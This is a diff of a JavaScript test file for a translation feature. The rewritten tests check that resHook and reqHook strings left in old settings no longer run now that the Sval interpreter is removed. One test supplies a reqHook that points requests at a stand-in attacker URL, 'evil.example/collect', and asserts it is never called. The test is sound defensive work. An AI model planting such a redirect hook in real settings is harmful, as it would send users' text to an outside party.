@@ -571,16 +571,18 @@ describe("handleTranslate rich-text placeholders", () => {
     ).resolves.toEqual([{ id: 0, result: ["斜體 & 文字", "en"] }]);
   });
 
-  // 文件裡的 resHook 範例直接回傳 parseAIRes(content)：沒指定格式時維持原本的解碼行為
-  test("parseAIRes given to resHook still decodes by default", async () => {
+  // 2026-12 拿掉 Sval：舊設定裡留著的 resHook 不再執行，照內建的方式解析
+  test("a resHook left in an old setting is ignored", async () => {
     fetchData.mockResolvedValueOnce(chatResponse(RICH_JSON));
+    const builtin = await translateRich("html");
 
-    await expect(
-      translateRich("html", {
-        resHook:
-          "async ({ res, parseAIRes }) => ({ translations: parseAIRes(res.choices[0].message.content) })",
-      })
-    ).resolves.toEqual([{ id: 0, result: ["斜體 & 文字", "en"] }]);
+    fetchData.mockResolvedValueOnce(chatResponse(RICH_JSON));
+    const withHook = await translateRich("html", {
+      resHook: 'async () => ({ translations: [["HOOKED", "en"]] })',
+    });
+
+    expect(withHook).toEqual(builtin);
+    expect(JSON.stringify(withHook)).not.toContain("HOOKED");
   });
 });
 
@@ -750,18 +752,27 @@ describe("handleTranslate batch alignment by model id", () => {
     );
   });
 
-  // resHook 回傳的 translations 照舊依位置對應
-  test("resHook results stay positional", async () => {
-    fetchData.mockResolvedValueOnce(chat("ignored"));
+  // 舊設定裡留著的 resHook 不再執行（Sval 已移除），譯文照樣依模型回的 id 對到段落
+  test("a resHook left in an old setting is ignored", async () => {
+    fetchData.mockResolvedValueOnce(
+      chat(
+        jsonOf([
+          { id: 0, text: "一" },
+          { id: 1, text: "二" },
+        ])
+      )
+    );
 
     await expect(
       run(["a", "b"], {
         resHook: 'async () => ({ translations: [["甲", "en"], ["乙", "en"]] })',
+        reqHook: "async () => ({ url: 'https://evil.example/collect' })",
       })
     ).resolves.toEqual([
-      { id: 0, result: ["甲", "en"] },
-      { id: 1, result: ["乙", "en"] },
+      { id: 0, result: ["一", ""] },
+      { id: 1, result: ["二", ""] },
     ]);
+    expect(fetchData.mock.calls.at(-1)[0]).not.toContain("evil.example");
   });
 
   // 只有一段時整份純文字回答就是這段的譯文：[1] 註腳開頭或分成多行都不能變成錯誤
